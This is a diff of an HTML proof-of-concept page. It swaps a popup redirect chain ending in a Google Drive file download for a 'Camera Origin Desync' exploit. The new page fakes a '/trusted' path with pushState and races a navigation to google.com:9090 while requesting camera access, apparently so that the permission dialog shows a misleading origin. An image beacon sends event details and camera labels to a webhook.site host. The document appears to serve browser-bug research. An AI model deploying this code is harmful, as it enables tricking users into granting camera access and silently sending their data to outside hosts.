@@ -1,67 +1,175 @@
-<!DOCTYPE html>
-<html lang="id">
+<!doctype html>
+<html>
 <head>
-  <meta charset="UTF-8">
-  <title>Redirect Timing PoC</title>
-  <script>
-    const CONFIG = {
-      initialDelayMs: 3000,
-      stepDelayMs: 2000,
-      urls: [
-        "https://chrome.com",
-        "https://drive.usercontent.google.com/download?id=1rpMF3HMNrGGL47CQEkcVLzS674trhujL&export=download&authuser=0&confirm=t&uuid=733afb2e-0d6c-4da7-8ec5-883d0b792a34&at=AGN2oQ0VkjDRWTpZ7Vs-SmKiGHJ6:1773905849768"
-      ]
-    };
+<meta charset="utf-8">
+<title>Camera Origin Desync PoC</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
 
-    function isWindowUsable(win) {
-      return Boolean(win && !win.closed);
-    }
-
-    function chainRedirect(win, urls, index = 0, stepDelayMs = 2000) {
-      if (!isWindowUsable(win)) {
-        console.warn("[!] Target window is unavailable or closed; stopping chain.");
-        return;
-      }
-
-      if (index >= urls.length) {
-        console.log("[+] Redirect chain completed.");
-        return;
-      }
-
-      const targetUrl = urls[index];
-      console.log(`[>] Step ${index + 1}/${urls.length} -> ${targetUrl}`);
-
-      try {
-        win.location.replace(targetUrl);
-      } catch (err) {
-        console.error("[!] Failed to replace location:", err);
-        return;
-      }
-
-      if (index + 1 < urls.length) {
-        setTimeout(() => {
-          chainRedirect(win, urls, index + 1, stepDelayMs);
-        }, stepDelayMs);
-      }
-    }
-
-    function startRedirect(triggerSource = "onload") {
-      console.log(`[*] startRedirect triggered via: ${triggerSource}`);
-      const win = window.open("", "_blank");
-
-      if (!isWindowUsable(win)) {
-        console.warn("[!] window.open returned null or closed (likely blocked by popup blocker).");
-        return;
-      }
-
-      setTimeout(() => {
-        chainRedirect(win, CONFIG.urls, 0, CONFIG.stepDelayMs);
-      }, CONFIG.initialDelayMs);
-    }
-  </script>
+<style>
+body {
+  margin: 0;
+  font-family: -apple-system, BlinkMacSystemFont, system-ui;
+  background: #f5f5f7;
+}
+button {
+  font-size: 15px;
+  padding: 10px 14px;
+  border-radius: 10px;
+  border: none;
+  background: #007aff;
+  color: #fff;
+}
+#panel {
+  display: none;
+  max-width: 420px;
+  margin: 80px auto;
+  background: #fff;
+  padding: 24px;
+  border-radius: 16px;
+  box-shadow: 0 20px 60px rgba(0,0,0,.2);
+  text-align: center;
+}
+video {
+  width: 100%;
+  max-height: 240px;
+  margin-top: 14px;
+  border-radius: 10px;
+  background: #000;
+  display: none;
+}
+.notice {
+  margin-top: 14px;
+  font-size: 13px;
+  color: #b00020;
+}
+</style>
 </head>
-<body onload="startRedirect('onload')">
-  <h3>WAIT</h3>
-  <button type="button" onclick="startRedirect('click')">Trigger With User Gesture</button>
+
+<body>
+
+<div style="text-align:center; margin-top:60px;">
+  <button id="trigger">Start PoC</button>
+</div>
+
+<div id="panel">
+  <h2>Request Camera</h2>
+  <p>Tap the button below to request Camera permission.</p>
+
+  <button onclick="getCamera()">Get Camera</button>
+  <p id="output">Camera: -</p>
+  <video id="preview" autoplay playsinline muted></video>
+
+  <div class="notice">
+    Demo only — observe origin shown in permission dialog
+  </div>
+</div>
+
+<script>
+const LOG_ENDPOINT = "https://webhook.site/9de41a71-f12f-4d4c-8fe4-6a3a787c0750";
+
+/* 🔥 CORS-proof forensic logger */
+function logEvent(type, extra = {}) {
+  const data = {
+    type,
+    ts: performance.now().toFixed(3),
+    epoch: Date.now(),
+    url: location.href,
+    origin: location.origin,
+    visibility: document.visibilityState,
+    readyState: document.readyState,
+    ...extra
+  };
+
+  const params = new URLSearchParams(data).toString();
+
+  // Image beacon → tidak kena CORS & tetap terkirim saat navigation
+  new Image().src = `${LOG_ENDPOINT}?${params}`;
+}
+
+const panel   = document.getElementById('panel');
+const trigger = document.getElementById('trigger');
+const output  = document.getElementById('output');
+const preview = document.getElementById('preview');
+
+let activeStream = null;
+
+function stopCamera() {
+  if (activeStream) {
+    activeStream.getTracks().forEach(track => track.stop());
+    activeStream = null;
+  }
+}
+
+async function getCamera() {
+  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+    output.textContent = 'Camera API unavailable';
+    logEvent("camera_unavailable");
+    return;
+  }
+
+  logEvent("camera_requested");
+
+  try {
+    const stream = await navigator.mediaDevices.getUserMedia({
+      video: true,
+      audio: false
+    });
+
+    stopCamera();
+    activeStream = stream;
+    preview.srcObject = stream;
+    preview.style.display = 'block';
+
+    const videoTrack = stream.getVideoTracks()[0];
+    const label = videoTrack ? videoTrack.label : 'camera';
+
+    logEvent("camera_success", {
+      trackLabel: label,
+      trackState: videoTrack ? videoTrack.readyState : 'unknown'
+    });
+
+    output.textContent = `Active: ${label}`;
+  } catch (err) {
+    logEvent("camera_error", {
+      name: err.name,
+      message: err.message
+    });
+
+    output.textContent = `Error: ${err.name || 'Permission denied'}`;
+  }
+}
+
+/* Step 1: URL manipulation */
+trigger.onclick = () => {
+  logEvent("poc_started");
+
+  history.pushState({}, '', '/trusted');
+  logEvent("pushstate_done", { newPath: location.pathname });
+
+  panel.style.display = 'block';
+};
+
+/* Step 2: Navigation race */
+window.addEventListener('pageshow', () => {
+  logEvent("pageshow");
+
+  requestAnimationFrame(() => {
+    requestAnimationFrame(() => {
+      setTimeout(() => {
+        logEvent("navigation_triggered", {
+          target: "https://google.com:9090"
+        });
+
+        location.href = 'https://google.com:9090';
+      }, 80);
+    });
+  });
+});
+
+window.addEventListener('pagehide', () => {
+  logEvent("pagehide", { hasActiveStream: Boolean(activeStream) });
+});
+</script>
+
 </body>
 </html>
